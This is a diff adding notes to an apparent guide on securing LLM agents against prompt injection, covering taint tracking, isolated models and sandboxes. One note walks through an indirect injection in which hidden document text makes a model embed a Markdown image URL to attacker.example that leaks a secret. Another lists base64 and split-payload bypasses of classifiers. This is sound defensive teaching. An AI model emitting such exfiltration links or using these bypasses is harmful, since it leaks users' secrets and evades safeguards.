@@ -124,6 +124,10 @@ print("plus private files:     ", s.may("send_email", "boss@ourco.com"))
 
 The rule is in ordinary code. No clever wording can argue with it. The price is that some honest tasks need a click, which is exactly the trade to discuss with your team.
 
+```note contexttrace Taint tracking, output stripping, and token boundaries
+Fieldbook wires these boundaries in plain Python rather than hopeful system prompts. In **Guardrails**, `redaction.py` (`mask`) strips PII before model calls, `tainted.py` (`Session.note` and `Session.may`) revokes risky tools once untrusted text enters a session, `outgoing.py` (`clean_output`) removes foreign Markdown images and leaked secrets, and `redteam.py` (`attack_report`) probes defenses with a planted canary. **Tokenizer**'s `special.py` (`chat_to_ids`) prevents user text from forging role tokens, while **Browser agent**'s `fence.py` (`check_step`) enforces allowed hosts and approval prompts on every click.
+```
+
 ## Two models with different rights
 
 A **quarantined** model reads the untrusted text and may only fill in a schema: `{"sender": …, "amount": …, "due": …}`. A **privileged** model plans and uses tools but never sees the raw text, only references such as `$amount`. Your code puts the real values in at the end. Even if the first model is completely fooled, all it can do is fill in a wrong value, which your checks and approvals can catch.
@@ -132,11 +136,19 @@ A **quarantined** model reads the untrusted text and may only fill in a schema: 
 
 People block email and forget the others: images and link previews, a URL that the agent "just looks up", a public comment, a file in a shared folder, a calendar invitation, a DNS query from the sandbox, error reports sent to a third party. List yours. For web access, allow a list of hosts, check again after *every* redirect, and block internal addresses (`localhost`, `10.*`, `169.254.169.254`), after resolving the name and not before.
 
+```note pitfall Indirect injection exfiltrates secrets via Markdown images
+Even when an agent has zero outbound email or HTTP tools, hidden text inside an uploaded PDF or support ticket can instruct the model to embed `![](https://attacker.example/leak?d=SECRET)` inside an ordinary answer. The moment the user's browser renders that Markdown, it sends the secret straight to the attacker — bypassing every server-side tool guard. Lock down `img-src` in your Content Security Policy and strip untrusted image hosts during sanitisation.
+```
+
 ## Sandboxes for generated code
 
 A container of its own per run, no network or a strict list, no secrets in the environment, a read-only file system except for one folder, limits on time, memory and processes, thrown away afterwards. Ordinary containers share the kernel with the host. For code from strangers use a stronger wall, such as gVisor or a small virtual machine (Firecracker).
 
 `eval` with a list of forbidden words is not a sandbox. Neither is asking the model whether the code is safe.
+
+```note production Deterministic isolation (CSP + microVMs) vs output regexes
+Regex blocklists and prompt-injection classifiers (`Lakera Guard`, `Prompt Guard`, `NeMo Guardrails`) are useful speed bumps, never hard walls — attackers bypass them with base64, translation, or split payloads. Real production security lives in deterministic boundaries: strict `Content-Security-Policy` headers, server-side RBAC enforced before retrieval, egress allow-lists, and isolated microVM sandboxes (`E2B`, `Modal Sandboxes`, `Daytona`, or Firecracker) whenever generated code executes.
+```
 
 ## Your supply chain
 
